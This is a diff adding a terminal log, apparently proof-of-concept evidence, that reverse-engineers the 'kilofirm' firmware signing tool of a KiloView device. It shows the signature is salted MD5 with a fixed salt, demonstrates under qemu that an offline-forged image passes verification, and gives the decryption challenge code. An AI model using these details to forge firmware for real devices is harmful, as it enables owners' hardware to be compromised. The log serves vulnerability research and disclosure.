@@ -1,0 +1,44 @@
+# vendor kilofirm (ARM EABI5, stripped, 10200 bytes), extracted from boot.tar.gz/rootfs.cpio.gz.u-boot
+$ readelf -d initrd_root/usr/bin/kilofirm | grep NEEDED
+ 0x00000001 (NEEDED)                     Shared library: [libc.so.6]
+ 0x00000001 (NEEDED)                     Shared library: [ld-linux-armhf.so.3]
+$ strings -t x initrd_root/usr/bin/kilofirm | grep -aE 'KiloView|--sign|--cha|--match'
+   1628     --match=<kilofirm-version-flag> : Current is 'wukong'
+   1664     --sign[=<check-sign>] : Get the signature. If <check-sign> specified, the return code indicates verification success or not.
+   16e8     --cha=<challenge-code> : Specify the decrypt challenge code.
+   1800 KiloViewFirmWare
+$ llvm-objdump -d --triple=thumbv7-linux-gnueabihf initrd_root/usr/bin/kilofirm | grep -E '^ +(8d6|8da|8e0|8e4|8ea|8ee|8f4|8f8):'
+     8d6: f242 3301    	movw	r3, #0x2301
+     8da: f2c6 7345    	movt	r3, #0x6745
+     8e0: f64a 3389    	movw	r3, #0xab89
+     8e4: f6ce 73cd    	movt	r3, #0xefcd
+     8ea: f64d 43fe    	movw	r3, #0xdcfe
+     8ee: f6c9 03ba    	movt	r3, #0x98ba
+     8f4: f245 4376    	movw	r3, #0x5476
+     8f8: f2c1 0332    	movt	r3, #0x1032
+$ xxd -s 0x2058 -l 32 initrd_root/usr/bin/kilofirm      # .data 0x12058: MD5 T[0..7] d76aa478 e8c7b756 242070db c1bdceee ...
+00002058: 78a4 6ad7 56b7 c7e8 db70 2024 eece bdc1  x.j.V....p $....
+00002068: af0f 7cf5 2ac6 8747 1346 30a8 0195 46fd  ..|.*..G.F0...F.
+
+# same binary under qemu-arm (qemu-arm version 10.2.1)
+$ printf '' | qemu-arm -L initrd_root initrd_root/usr/bin/kilofirm --match=wukong --sign        # empty input: state = raw salt
+4b696c6f566965774669726d57617265
+  [exit 0]
+$ tail -n+16 orig.bin | qemu-arm -L initrd_root initrd_root/usr/bin/kilofirm --match=wukong --sign     # ORIGINAL payload (133,601,280 bytes)
+3f78da1b58276b0c7d0440f5b8ae07fb
+  [exit 0]
+$ head -n 15 orig.bin | grep -a '^SIGN='
+SIGN="3f78da1b58276b0c7d0440f5b8ae07fb"
+$ head -n 15 forged/c_forged.bin | grep -a '^SIGN='    # image forged offline by poc/forge_firmware.py
+SIGN="d0435a5cfceb41cee4373b6a41347b94"
+$ tail -n+16 forged/c_forged.bin | qemu-arm -L initrd_root initrd_root/usr/bin/kilofirm --match=wukong --sign
+d0435a5cfceb41cee4373b6a41347b94
+  [exit 0]
+$ tail -n+16 forged/c_forged.bin | qemu-arm -L initrd_root initrd_root/usr/bin/kilofirm --match=wukong --cha=b11989b059b3290e69e4a354a95c1f7f | tar tv
+-rwxr-xr-x 0/0             345 1970-01-01 08:00 update.sh
+  [tar exit 0]
+$ head -n 15 forged/a_wrong_sign.bin | grep -a '^SIGN='  # control: same payload, zero SIGN
+SIGN="00000000000000000000000000000000"
+$ tail -n+16 forged/a_wrong_sign.bin | qemu-arm -L initrd_root initrd_root/usr/bin/kilofirm --match=wukong --sign
+d0435a5cfceb41cee4373b6a41347b94
+  [exit 0]
